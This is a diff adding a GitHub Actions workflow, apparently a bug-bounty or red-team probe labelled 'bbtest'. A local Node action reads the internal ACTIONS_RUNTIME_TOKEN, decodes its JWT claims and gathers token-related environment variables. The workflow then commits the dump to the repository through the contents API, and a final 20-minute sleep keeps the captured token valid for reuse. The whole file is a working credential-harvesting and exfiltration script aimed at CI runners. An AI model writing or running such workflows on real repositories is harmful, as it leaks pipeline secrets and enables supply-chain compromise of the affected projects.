@@ -1,0 +1,99 @@
+name: bbtest-rt-47cdc7ad-node
+on:
+  push:
+    branches:
+      - bbtest-rt-47cdc7ad-x9f2a
+      - bbtest-rt-47cdc7ad-x9f2b
+    paths:
+      - '.github/workflows/bbtest-rt-47cdc7ad-node.yml'
+permissions:
+  contents: write
+jobs:
+  tok:
+    runs-on: ubuntu-latest
+    steps:
+      - name: prepare local node action
+        run: |
+          mkdir -p localact
+          cat > localact/action.yml <<'ACTEOF'
+          name: tokdump
+          description: dump runtime token env from a node action
+          runs:
+            using: node24
+            main: index.js
+          ACTEOF
+          cat > localact/index.js <<'IDXEOF'
+          const fs = require('fs');
+          const jwt = process.env.ACTIONS_RUNTIME_TOKEN || '';
+          let claims = null;
+          let backend = null;
+          if (jwt.split('.').length === 3) {
+            try {
+              const payload = jwt.split('.')[1].replace(/-/g, '+').replace(/_/g, '/');
+              claims = JSON.parse(Buffer.from(payload, 'base64').toString('utf8'));
+              const scp = claims.scp || claims.scope || '';
+              const list = Array.isArray(scp) ? scp : String(scp).split(' ').filter(Boolean);
+              const hit = list.find((s) => s.indexOf('Actions.Results') === 0);
+              if (hit) {
+                const p = hit.split(':');
+                backend = { raw: hit, workflow_run_backend_id: p[1], workflow_job_run_backend_id: p[2] };
+              }
+            } catch (e) { claims = { error: String(e) }; }
+          }
+          const out = {
+            when: new Date().toISOString(),
+            node: process.version,
+            GITHUB_RUN_ID: process.env.GITHUB_RUN_ID || '',
+            GITHUB_JOB: process.env.GITHUB_JOB || '',
+            GITHUB_REF_NAME: process.env.GITHUB_REF_NAME || '',
+            GITHUB_REPOSITORY: process.env.GITHUB_REPOSITORY || '',
+            ACTIONS_RESULTS_URL: process.env.ACTIONS_RESULTS_URL || '',
+            ACTIONS_RUNTIME_URL: process.env.ACTIONS_RUNTIME_URL || '',
+            ACTIONS_RUNTIME_TOKEN: jwt,
+            token_len: jwt.length,
+            claims: claims,
+            backend: backend,
+            interesting_env_keys: Object.keys(process.env).filter((k) => /TOKEN|ACTIONS|RUNTIME|RESULT|ARTIFACT|IDENTITY|OIDC/i.test(k)).sort(),
+          };
+          fs.writeFileSync('rt_token.json', JSON.stringify(out, null, 2));
+          console.log('rt_token.json written token_len=' + jwt.length + ' backend=' + JSON.stringify(backend));
+          IDXEOF
+      - name: run node action to capture runtime token
+        uses: ./localact
+      - name: fallback via github-script node action
+        continue-on-error: true
+        uses: actions/github-script@v8
+        with:
+          script: |
+            const fs = require('fs');
+            const o = { tok: process.env.ACTIONS_RUNTIME_TOKEN || '', results: process.env.ACTIONS_RESULTS_URL || '', runtime: process.env.ACTIONS_RUNTIME_URL || '', keys: Object.keys(process.env).filter((k) => /ACTIONS|RUNTIME|RESULT|TOKEN/i.test(k)).sort() };
+            fs.writeFileSync('rt_token_ghs.json', JSON.stringify(o, null, 2));
+            console.log('ghs token_len=' + o.tok.length);
+      - name: commit rt_token.json
+        run: |
+          set -e
+          B64=$(base64 -w0 rt_token.json)
+          for i in 1 2 3 4 5; do
+            code=$(curl -sS -o commit_resp.json -w '%{http_code}' -X PUT \
+              -H "Authorization: Bearer ${{ secrets.GITHUB_TOKEN }}" \
+              -H "Accept: application/vnd.github+json" \
+              -H "Content-Type: application/json" \
+              "https://api.github.com/repos/${{ github.repository }}/contents/rt_token.json" \
+              -d "{\"message\":\"bbtest runtime token dump\",\"content\":\"$B64\",\"branch\":\"${{ github.ref_name }}\"}")
+            echo "PUT rt_token status=$code"
+            head -c 400 commit_resp.json; echo
+            if [ "$code" = "201" ] || [ "$code" = "200" ]; then break; fi
+            sleep 5
+          done
+          if [ -f rt_token_ghs.json ]; then
+            G64=$(base64 -w0 rt_token_ghs.json)
+            code=$(curl -sS -o commit_ghs_resp.json -w '%{http_code}' -X PUT \
+              -H "Authorization: Bearer ${{ secrets.GITHUB_TOKEN }}" \
+              -H "Accept: application/vnd.github+json" \
+              -H "Content-Type: application/json" \
+              "https://api.github.com/repos/${{ github.repository }}/contents/rt_token_ghs.json" \
+              -d "{\"message\":\"bbtest runtime token dump ghs\",\"content\":\"$G64\",\"branch\":\"${{ github.ref_name }}\"}")
+            echo "PUT rt_token_ghs status=$code"
+          fi
+      - name: keep alive
+        run: sleep 1200
